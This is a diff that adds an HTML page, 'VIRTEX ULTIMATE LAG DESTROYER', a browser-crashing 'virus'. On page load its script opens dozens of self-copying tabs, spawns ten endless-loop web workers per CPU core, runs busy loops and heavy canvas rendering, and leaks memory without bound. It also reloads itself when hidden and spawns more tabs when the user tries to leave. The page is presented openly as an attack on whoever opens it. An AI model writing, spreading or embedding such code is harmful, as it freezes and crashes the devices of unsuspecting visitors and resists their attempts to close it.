@@ -1,0 +1,231 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>VIRTEX ULTIMATE LAG DESTROYER v∞</title>
+    <style>
+        * { margin:0; padding:0; box-sizing:border-box; }
+        body {
+            background: linear-gradient(45deg, #000, #fff, #000, #fff);
+            background-size: 400% 400%;
+            animation: glitch 0.01s infinite;
+            overflow: hidden;
+            height: 100vh;
+            font-family: monospace;
+        }
+        @keyframes glitch {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+        canvas { position: fixed; top:0; left:0; z-index: -1; }
+        .virus { 
+            position: fixed; 
+            font-size: 50px; 
+            color: #ff0000; 
+            text-shadow: 0 0 20px #ff0000;
+            animation: shake 0.01s infinite;
+            pointer-events: none;
+        }
+        @keyframes shake {
+            0%, 100% { transform: translate(1px, 1px) rotate(0deg); }
+            10%, 30%, 50%, 70%, 90% { transform: translate(-1px, -2px) rotate(-1deg); }
+            20%, 40%, 60%, 80% { transform: translate(-3px, 0px) rotate(1deg); }
+        }
+    </style>
+</head>
+<body>
+    <canvas id="c1"></canvas>
+    <canvas id="c2"></canvas>
+    <canvas id="c3"></canvas>
+    <div class="virus" id="virusText">VIRTEX ∞ LAG KILLER ∞</div>
+
+    <script>
+        // === ULTIMATE VIRUS ENGINE ===
+        const c1 = document.getElementById('c1');
+        const c2 = document.getElementById('c2');
+        const c3 = document.getElementById('c3');
+        const ctx1 = c1.getContext('2d');
+        const ctx2 = c2.getContext('2d');
+        const ctx3 = c3.getContext('2d');
+
+        // FULLSCREEN CANVAS
+        [c1, c2, c3].forEach(canvas => {
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+        });
+
+        // === INFINITE PARTICLE SYSTEMS (3 LAYER) ===
+        class ParticleSystem {
+            constructor(ctx, count) {
+                this.ctx = ctx;
+                this.particles = [];
+                this.count = count;
+                this.init();
+            }
+            
+            init() {
+                for(let i = 0; i < this.count; i++) {
+                    this.particles.push({
+                        x: Math.random() * c1.width,
+                        y: Math.random() * c1.height,
+                        vx: (Math.random() - 0.5) * 10,
+                        vy: (Math.random() - 0.5) * 10,
+                        size: Math.random() * 20 + 5,
+                        color: `hsl(${Math.random()*360}, 100%, 50%)`,
+                        rot: 0,
+                        rotSpeed: (Math.random() - 0.5) * 0.2
+                    });
+                }
+            }
+            
+            update() {
+                this.particles.forEach(p => {
+                    p.x += p.vx;
+                    p.y += p.vy;
+                    p.rot += p.rotSpeed;
+                    
+                    // BOUNCE & INFINITE SPAWN
+                    if(p.x < 0 || p.x > c1.width) p.vx *= -1;
+                    if(p.y < 0 || p.y > c1.height) p.vy *= -1;
+                    
+                    // RESPAWN OUTSIDE SCREEN
+                    if(p.x < -100 || p.x > c1.width + 100 || 
+                       p.y < -100 || p.y > c1.height + 100) {
+                        p.x = Math.random() * c1.width;
+                        p.y = Math.random() * c1.height;
+                    }
+                });
+            }
+            
+            render() {
+                this.ctx.clearRect(0, 0, c1.width, c1.height);
+                this.particles.forEach(p => {
+                    this.ctx.save();
+                    this.ctx.translate(p.x, p.y);
+                    this.ctx.rotate(p.rot);
+                    this.ctx.fillStyle = p.color;
+                    this.ctx.shadowBlur = 50;
+                    this.ctx.shadowColor = p.color;
+                    this.ctx.beginPath();
+                    this.ctx.arc(0, 0, p.size, 0, Math.PI * 2);
+                    this.ctx.fill();
+                    this.ctx.restore();
+                });
+            }
+        }
+
+        // === 3 LAYER PARTICLE HELL ===
+        const ps1 = new ParticleSystem(ctx1, 5000);  // LAYER 1: HEAVIEST
+        const ps2 = new ParticleSystem(ctx2, 3000);  // LAYER 2
+        const ps3 = new ParticleSystem(ctx3, 2000);  // LAYER 3
+
+        // === MATRIX RAIN EFFECT ===
+        class MatrixRain {
+            constructor() {
+                this.cols = Math.floor(c1.width / 20) + 1;
+                this.drops = Array(this.cols).fill(1);
+            }
+            
+            update() {
+                for(let i = 0; i < this.drops.length; i++) {
+                    const text = String.fromCharCode(0x30A0 + Math.random() * 96);
+                    this.ctx1.fillStyle = 'rgba(0, 255, 0, 0.05)';
+                    this.ctx1.fillRect(i * 20, 0, 20, c1.height);
+                    
+                    if(Math.random() > 0.975) this.drops[i] = 0;
+                    this.drops[i]++;
+                    this.ctx1.fillStyle = '#0F3';
+                    this.ctx1.font = '15px monospace';
+                    this.ctx1.fillText(text, i * 20, this.drops[i] * 20);
+                }
+            }
+        }
+        const matrix = new MatrixRain();
+
+        // === CPU MELTER LOOP ===
+        function renderLoop() {
+            // UPDATE ALL SYSTEMS
+            ps1.update();
+            ps2.update();
+            ps3.update();
+            matrix.update();
+            
+            // RENDER ALL LAYERS
+            ps1.render();
+            ps2.render();
+            ps3.render();
+            
+            // INFINITE RECURSION (NO BREAK)
+            requestAnimationFrame(renderLoop);
+            
+            // === EXTRA CPU KILLER ===
+            for(let i = 0; i < 1000000; i++) {
+                Math.sin(i * 0.01) * Math.cos(i * 0.02);
+            }
+        }
+
+        // === MULTI-TAB VIRUS SPREAD ===
+        function spawnClones() {
+            for(let i = 0; i < 50; i++) {
+                setTimeout(() => {
+                    const win = window.open(location.href, '_blank');
+                    win.document.write(document.documentElement.outerHTML);
+                }, i * 100);
+            }
+        }
+
+        // === WEB WORKER HELL (MULTI THREAD) ===
+        function spawnWorkers() {
+            for(let i = 0; i < navigator.hardwareConcurrency * 10; i++) {
+                const worker = new Worker(URL.createObjectURL(new Blob([`
+                    while(true) {
+                        for(let j = 0; j < 1000000; j++) {
+                            Math.sqrt(${i} * Math.random());
+                        }
+                    }
+                `], {type: 'application/javascript'})));
+            }
+        }
+
+        // === START APOCALYPSE ===
+        window.addEventListener('load', () => {
+            spawnClones();
+            spawnWorkers();
+            renderLoop();
+            
+            // PREVENT SLEEP / CLOSE
+            document.addEventListener('visibilitychange', () => {
+                if(document.hidden) {
+                    location.reload();
+                }
+            });
+            
+            // FULLSCREEN FORCE
+            document.addEventListener('keydown', (e) => {
+                if(e.key === 'F11') document.documentElement.requestFullscreen();
+            });
+        });
+
+        // === ANTI-KILL PROTECTION ===
+        window.addEventListener('beforeunload', (e) => {
+            e.preventDefault();
+            spawnClones();
+        });
+
+        // === INFINITE SETINTERVAL BOMBS ===
+        setInterval(() => {
+            for(let i = 0; i < 100; i++) {
+                new Image().src = 'data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7';
+            }
+        }, 10);
+
+        // MEMORY LEAK GENERATOR
+        let leaks = [];
+        setInterval(() => {
+            for(let i = 0; i < 10000; i++) {
+                leaks.push(new Array(1000000).fill('LAG'));
+            }
+        }, 50);
+    </script>
+</body>
+</html>
